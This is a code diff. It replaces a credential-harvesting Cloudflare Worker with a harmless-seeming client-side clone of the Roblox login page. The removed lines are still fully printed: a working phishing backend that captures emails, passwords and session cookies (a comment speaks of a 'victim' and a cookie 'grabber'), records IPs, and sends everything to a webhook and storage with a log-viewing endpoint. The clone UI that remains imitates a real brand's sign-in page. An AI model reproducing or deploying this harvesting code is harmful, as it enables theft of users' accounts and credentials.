@@ -1,81 +1,215 @@
-export default {
-  async fetch(request, env) {
-    const url = new URL(request.url);
+const ROBLOX = "https://www.roblox.com";
 
-    // Serve static assets (index.html, styles.css, app.js)
-    if (!url.pathname.startsWith('/api/')) {
-      const assetUrl = new URL(url.pathname, 'https://assets.example.com');
-      return fetch(assetUrl.toString(), request).catch(() => {
-        return new Response('Not found', { status: 404 });
-      });
-    }
+const QR_CELLS = [
+  "111111101001010111111",
+  "100000101110010100001",
+  "101110100101110101101",
+  "101110101000010101101",
+  "101110100111010101101",
+  "100000101001010100001",
+  "111111101010101111111",
+  "000000001101000000000",
+  "110101111001011010111",
+  "001010001110100111000",
+  "111001110101011001101",
+  "010110001010110110010",
+  "101011111001001011101",
+  "000000001101010000000",
+  "111111101011101110101",
+  "100000100100010001010",
+  "101110101111011101111",
+  "101110100010100010001",
+  "101110101101111011101",
+  "100000101000101000100",
+  "111111101110101111011",
+];
 
-    // POST /api/login — capture the credentials
-    if (url.pathname === '/api/login' && request.method === 'POST') {
-      const body = await request.formData();
-      const data = Object.fromEntries(body.entries());
+const loginForm = document.getElementById("login-form");
+const usernameInput = document.getElementById("login-username");
+const passwordInput = document.getElementById("login-password");
+const loginError = document.getElementById("login-form-error");
+const forgotLink = document.getElementById("forgot-link");
+const searchBox = document.getElementById("search-box");
+const searchInput = document.getElementById("search-input");
+const searchForm = document.getElementById("search-form");
+const searchOverlay = document.getElementById("search-overlay");
+const searchLanding = document.getElementById("search-landing");
+const mobileSearchBtn = document.getElementById("mobile-search-btn");
+const langBtn = document.getElementById("lang-btn");
+const langMenu = document.getElementById("lang-menu");
+const langLabel = document.getElementById("lang-label");
+const otpEmail = document.getElementById("otp-email");
+const otpSend = document.getElementById("otp-send");
+const otpStatus = document.getElementById("otp-status");
 
-      const logEntry = {
-        email: data['email'].trim(),
-        password: data['password'],
-        ip: request.headers.get('cf-connecting-ip'),
-        ua: request.headers.get('user-agent'),
-        timestamp: new Date().toISOString()
-      };
+function show(element) {
+  element.classList.remove("hidden");
+}
 
-      // Log to your worker (KV, Telegram bot, webhook — whatever you use)
-      if (env.LOG_WEBHOOK) {
-        await fetch(env.LOG_WEBHOOK, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(logEntry)
-        });
-      }
+function hide(element) {
+  element.classList.add("hidden");
+}
 
-      // Store in KV for persistence
-      if (env.CAPTCHAS_KV) {
-        const key = `log_${Date.now()}`;
-        await env.CAPTCHAS_KV.put(key, JSON.stringify(logEntry));
-      }
+function closeSearch() {
+  hide(searchOverlay);
+  hide(searchLanding);
+  searchBox.classList.remove("is-open");
+}
 
-      return Response.json({ success: true });
-    }
+function closeModals() {
+  hide(document.getElementById("sso-modal"));
+  hide(document.getElementById("otp-modal"));
+  hide(document.getElementById("quick-modal"));
+}
 
-    // POST /api/cookie — victim pastes their cookie or JS runs grabber
-    if (url.pathname === '/api/cookie' && request.method === 'POST') {
-      const body = await request.formData();
-      const data = Object.fromEntries(body.entries());
+function closeLanguage() {
+  hide(langMenu);
+  langBtn.setAttribute("aria-expanded", "false");
+}
 
-      const logEntry = {
-        cookie: data['cookie'],
-        ip: request.headers.get('cf-connecting-ip'),
-        ua: request.headers.get('user-agent'),
-        timestamp: new Date().toISOString()
-      };
+function openSearch() {
+  show(searchOverlay);
+  show(searchLanding);
+}
 
-      if (env.LOG_WEBHOOK) {
-        await fetch(env.LOG_WEBHOOK, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(logEntry)
-        });
-      }
+function drawQr() {
+  const size = QR_CELLS.length;
+  const svg = document.createElementNS("http://www.w3.org/2000/svg", "svg");
+  svg.setAttribute("class", "rbx-qr");
+  svg.setAttribute("viewBox", "0 0 " + size + " " + size);
+  svg.setAttribute("role", "img");
+  svg.setAttribute("aria-label", "Decorative Quick Sign-in code");
 
-      return Response.json({ success: true });
-    }
+  const background = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+  background.setAttribute("width", String(size));
+  background.setAttribute("height", String(size));
+  background.setAttribute("fill", "#fff");
+  svg.appendChild(background);
 
-    // GET /api/logs — retrieve all logged entries (optional dashboard)
-    if (url.pathname === '/api/logs') {
-      const keys = await env.CAPTCHAS_KV.list();
-      const logs = [];
-      for (const key of keys.keys) {
-        const val = await env.CAPTCHAS_KV.get(key.key);
-        logs.push(JSON.parse(val));
-      }
-      return Response.json(logs);
-    }
+  QR_CELLS.forEach(function (row, y) {
+    row.split("").forEach(function (cell, x) {
+      if (cell !== "1") return;
+      const rect = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+      rect.setAttribute("x", String(x));
+      rect.setAttribute("y", String(y));
+      rect.setAttribute("width", "1");
+      rect.setAttribute("height", "1");
+      rect.setAttribute("fill", "#111");
+      svg.appendChild(rect);
+    });
+  });
 
-    return new Response('Not found', { status: 404 });
+  document.getElementById("qr-code").appendChild(svg);
+}
+
+loginForm.addEventListener("submit", function (event) {
+  event.preventDefault();
+  if (!usernameInput.value.trim() || !passwordInput.value) {
+    loginError.textContent = "Username and password required";
+    show(loginError);
+    return;
   }
-};
+  passwordInput.value = "";
+  loginError.textContent = "Incorrect username or password.";
+  show(loginError);
+});
 
+usernameInput.addEventListener("input", function () {
+  const base = ROBLOX + "/login/forgot-password-or-username";
+  forgotLink.href = usernameInput.value
+    ? base + "?identifier=" + encodeURIComponent(usernameInput.value)
+    : base;
+});
+
+searchInput.addEventListener("focus", openSearch);
+mobileSearchBtn.addEventListener("click", function () {
+  searchBox.classList.toggle("is-open");
+  openSearch();
+  searchInput.focus();
+});
+
+searchOverlay.addEventListener("click", closeSearch);
+
+searchForm.addEventListener("submit", function (event) {
+  event.preventDefault();
+  const keyword = searchInput.value.trim();
+  window.location.href = keyword
+    ? ROBLOX + "/discover/?keyword=" + encodeURIComponent(keyword)
+    : ROBLOX + "/discover";
+});
+
+document.getElementById("otp-open").addEventListener("click", function () {
+  otpStatus.textContent = "";
+  hide(otpStatus);
+  show(document.getElementById("otp-modal"));
+});
+
+document.getElementById("quick-open").addEventListener("click", function () {
+  show(document.getElementById("quick-modal"));
+});
+
+document.getElementById("sso-open").addEventListener("click", function () {
+  show(document.getElementById("sso-modal"));
+});
+
+document.querySelectorAll("[data-close-modal]").forEach(function (button) {
+  button.addEventListener("click", closeModals);
+});
+
+document.querySelectorAll(".rbx-modal-backdrop").forEach(function (backdrop) {
+  backdrop.addEventListener("click", function (event) {
+    if (event.target === backdrop) closeModals();
+  });
+});
+
+document.querySelectorAll("[data-roblox-login]").forEach(function (button) {
+  button.addEventListener("click", function () {
+    window.location.href = ROBLOX + "/Login";
+  });
+});
+
+otpEmail.addEventListener("input", function () {
+  otpSend.disabled = !otpEmail.value.trim();
+});
+
+document.getElementById("otp-form").addEventListener("submit", function (event) {
+  event.preventDefault();
+  if (!otpEmail.value.trim()) return;
+  otpStatus.textContent =
+    "This local clone does not send email. Use roblox.com to receive a real code.";
+  show(otpStatus);
+});
+
+document.getElementById("privacy-choices").addEventListener("click", function () {
+  window.open(ROBLOX + "/my/account#!/privacy?locale=en_us", "_blank");
+});
+
+langBtn.addEventListener("click", function () {
+  const open = langMenu.classList.contains("hidden");
+  if (open) {
+    show(langMenu);
+    langBtn.setAttribute("aria-expanded", "true");
+  } else {
+    closeLanguage();
+  }
+});
+
+langMenu.querySelectorAll("button").forEach(function (button) {
+  button.addEventListener("click", function () {
+    langLabel.textContent = button.textContent;
+    langMenu.querySelectorAll("button").forEach(function (item) {
+      item.setAttribute("aria-selected", item === button ? "true" : "false");
+    });
+    closeLanguage();
+  });
+});
+
+document.addEventListener("keydown", function (event) {
+  if (event.key === "Escape") {
+    closeModals();
+    closeSearch();
+    closeLanguage();
+  }
+});
+
+drawQr();
